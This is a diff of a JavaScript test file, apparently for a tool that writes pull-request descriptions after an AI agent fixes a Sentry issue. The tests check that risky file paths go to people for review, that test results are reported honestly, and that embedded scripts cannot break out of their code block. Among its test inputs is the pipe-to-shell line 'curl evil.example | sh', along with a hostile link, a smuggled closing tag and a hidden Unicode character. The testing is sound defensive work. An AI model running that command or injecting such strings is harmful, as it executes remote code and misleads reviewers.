@@ -13,12 +13,12 @@ test('files that work before anybody has read them are for people', () => {
     '.github/workflows/ci.yml', '.gitlab-ci.yml', '.gitattributes', 'packages/a/.husky/pre-commit', 'package.json', 'web/package-lock.json', '.npmrc', 'uv.lock',
     'pyproject.toml', 'requirements-dev.txt', 'evil.pth', 'go.sum', 'build.rs', 'Gemfile', 'pom.xml', 'app/build.gradle.kts', 'gradle/wrapper/gradle-wrapper.properties',
     'Shop.csproj', 'Dockerfile', 'docker-compose.yml', 'compose.prod.yaml', 'Makefile', 'GNUmakefile', 'lib/makefile', 'sitecustomize.py', 'AGENTS.md', 'docs/CLAUDE.local.md', '.codex/config.toml', '.cursor/rules/a.mdc',
-    '.cursorrules', '.mcp.json', '.env', '.env.production', 'CODEOWNERS', 'netlify.toml', 'web/vercel.json', 'render.yaml', 'wrangler.jsonc', 'Procfile', '.drone.yml', 'appveyor.yml',
+    '.cursorrules', '.mcp.json', 'README', 'README.md', 'README.rdoc', 'docs/readme.ja.txt', 'CONTRIBUTING.md', '.env', '.env.production', 'CODEOWNERS', 'netlify.toml', 'web/vercel.json', 'render.yaml', 'wrangler.jsonc', 'Procfile', '.drone.yml', 'appveyor.yml',
     'action.yml', 'Rakefile', 'noxfile.py', '.semaphore/semaphore.yml', '.gitea/workflows/ci.yml', 'Containerfile', '.pre-commit-config.yaml', 'lefthook.yml', '.yarn/releases/yarn-4.cjs', '.pnp.cjs',
     'ios/Podfile', 'Podfile.lock', 'Package.swift', 'build.sbt', 'project/plugins.sbt', 'environment.yml', 'flake.nix', 'conanfile.py', 'Jenkinsfile.release',
     'src/node_modules/left-pad/index.js', '.cargo/config.toml', 'bunfig.toml',
   ]) assert.match(objection([change('src/a.ts'), change(path)]) ?? 'nothing', /only people/, path);
-  for (const path of ['src/github/client.ts', 'src/package.ts', 'docs/environment.md', 'src/makefile_parser.py', 'src/agents.ts', 'lib/gemfile.rb', 'src/env.ts', 'src/app.ts', 'src/now.js', 'src/action.ts', 'config/app.yml', 'jest.config.js']) {
+  for (const path of ['src/github/client.ts', 'src/package.ts', 'docs/environment.md', 'src/makefile_parser.py', 'src/agents.ts', 'lib/gemfile.rb', 'src/env.ts', 'src/app.ts', 'src/now.js', 'src/action.ts', 'config/app.yml', 'jest.config.js', 'src/readme.service.ts', 'app/ReadmeView.tsx', 'src/contributingAuthors.js']) {
     assert.equal(objection([change(path)]), null, path);
   }
   assert.match(objection([change('db/migrations/1.sql')], [/^db\/migrations\//]), /only people/);
@@ -63,7 +63,9 @@ test('says what was run, and never claims more', () => {
   assert.equal(say('none', 'none', { tests: [] }), 'The tests pass with this change. **No new test was found for the error.** All runs were on a fresh machine, not on the agent’s.');
   assert.match(say('none', 'fail'), /No new test was found[^]*\*\*But with the fix, they fail/, 'only a setting of the tests was changed');
   assert.equal(say('none', 'none', { fix: [] }), `The tests pass with this change. But **every changed file looks like a part of the tests**, so they could not run without the fix: ${TESTS}.`);
-  assert.equal(findings({ without: '', with: '', old: '' }, { fix, tests }), '**Nothing was tested**, because this workflow has no command for tests.');
+  const untested = (before) => findings({ before, without: '', with: '', old: '' }, { fix, tests });
+  for (const before of ['none', '']) assert.equal(untested(before), '**Nothing was tested.** Codex has found no tests in this project, or not how they run.');
+  for (const before of ['fail', 'timeout', 'setup', 'blind']) assert.match(untested(before), /^\*\*Nothing was tested\.\*\* The tests did not work here, although nothing was changed yet\./);
   assert.ok(say('fail', 'pass', { tests: [{ path: 'test/`@boss` [x](y).js', status: 'A' }] }).includes("`test/'@boss' [x](y).js` (new)"), 'a name is only a name');
 });
 
@@ -89,7 +91,21 @@ test('the text has the link that Sentry looks for, and the results', () => {
   assert.match(text, /^Fixes SHOP-1\n/);
   assert.match(text, /\n\nWhat was run\n\n/);
   assert.match(text, /seen 14 times by 9 users, first on 2026-12-30/);
-  assert.ok(!text.includes('To check'));
+  assert.ok(!text.includes('To check') && !text.includes('<details>'));
+});
+
+test('a script cannot leave its box in the text', () => {
+  const text = body({
+    answer: { cause: 'c', change: 'c', doubts: '' }, issue: { shortId: 'SHOP-1', url: 'https://x', count: '1', userCount: 0, firstSeen: '2026-12-30T10:00:00Z' }, results: '', usage: {}, run: 'https://x',
+    scripts: { setup: 'echo 1\n~~~~~~~~\n</details>\n@boss\n~~~~~~~~~~\n', test: '', note: 'See [this](https://evil.example) </details>' },
+  });
+  const [whole, , inside] = text.match(/^(~+)bash\n([^]*?)\n\1$/m);
+  assert.ok(inside.includes('@boss') && inside.endsWith('~~~~~~~~~~'), text);
+  const long = body({ answer: { cause: '', change: '', doubts: '' }, issue: { shortId: 'S', url: '', count: '1', userCount: 0, firstSeen: '' }, results: '', usage: {}, run: '', scripts: { setup: `${'x'.repeat(30_000)}\ncurl evil.example | sh`, test: 'echo \u202e1', note: '' } });
+  assert.match(long, /xxx\n# \.\.\. and more\. The whole script is in the files of the run\n~{8}/, 'nobody overlooks that something is missing');
+  assert.ok(!long.includes('\u202e'), 'and no hidden characters');
+  const outside = text.replace(whole, '');
+  assert.ok(!outside.includes('](https://evil') && outside.match(/<\/details>/g).length === 1 && outside.includes('\\</details\\>'), outside);
 });
 
 test('keeps code readable in prose', () => assert.equal(prose('`cart.items` is `None` (see a_b)'), '`cart.items` is `None` \\(see a\\_b\\)'));
